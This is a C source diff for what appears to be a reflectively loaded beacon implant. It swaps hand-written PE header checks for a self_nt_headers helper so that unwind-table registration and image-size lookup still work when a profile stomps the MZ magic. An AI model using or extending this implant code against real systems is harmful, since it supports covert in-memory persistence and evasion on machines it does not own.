@@ -4,6 +4,7 @@
 #include "ReflectiveLoader.h"
 #include "beacon.h"
 #include "datastore.h"
+#include "selfimage.h"
 
 // Note: REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR and REFLECTIVEDLLINJECTION_CUSTOM_DLLMAIN are
 // defined in the project properties (Properties->C++->Preprocessor) so as we can specify our own 
@@ -34,12 +35,14 @@ static void settings_init_once(HINSTANCE hinstDLL) {
  * (0xC0000028, ExceptionAddress=0; dumps 10052/11140/5552) because
  * RtlLookupFunctionEntry returned NULL for beacon addresses. OS-loaded
  * PEs get this from the loader; reflective DLLs must do it themselves.
- * Resolved dynamically (no new import), idempotent, never removed. */
+ * Resolved dynamically (no new import), idempotent, never removed.
+ * The header is found through self_nt_headers: with "is it MZ" here, a
+ * profile's magic_mz that does not start with MZ left the beacon without
+ * its unwind table. */
 static void register_exception_tables(HINSTANCE hinstDLL) {
 	typedef BOOL (WINAPI *fnRAFT)(void *, DWORD, ULONG64);
 	fnRAFT fn;
 	unsigned char * img;
-	IMAGE_DOS_HEADER * dos;
 	IMAGE_NT_HEADERS * nt;
 	IMAGE_DATA_DIRECTORY * ex;
 	HMODULE ntdll;
@@ -52,11 +55,8 @@ static void register_exception_tables(HINSTANCE hinstDLL) {
 		if (!VirtualQuery(img, &mbi, sizeof(mbi)) || mbi.State != MEM_COMMIT)
 			return;
 	}
-	dos = (IMAGE_DOS_HEADER *)img;
-	if (dos->e_magic != 0x5A4D || dos->e_lfanew <= 0 || dos->e_lfanew > 0x1000)
-		return;
-	nt = (IMAGE_NT_HEADERS *)(img + dos->e_lfanew);
-	if (nt->Signature != 0x00004550)
+	nt = self_nt_headers(img);
+	if (nt == NULL)
 		return;
 	if (nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC)
 		return; /* x86 has no .pdata walk */
@@ -105,11 +105,9 @@ static void container_release(LPVOID lpReserved, HINSTANCE hinstDLL) {
 	img = (unsigned char *)hinstDLL;
 	img_end = NULL;
 	if (img != NULL) {
-		DWORD lfanew = *(DWORD *)(img + 0x3C);
-		if (lfanew < 0x1000 && *(DWORD *)(img + lfanew) == 0x00004550) {
-			DWORD soi = *(DWORD *)(img + lfanew + 24 + 0x38);
-			img_end = img + soi;
-		}
+		IMAGE_NT_HEADERS * nth = self_nt_headers(img);
+		if (nth != NULL)
+			img_end = img + nth->OptionalHeader.SizeOfImage;
 	}
 	if ((unsigned char *)mbi.AllocationBase < img_end &&
 	    (unsigned char *)mbi.AllocationBase + mbi.RegionSize > img)
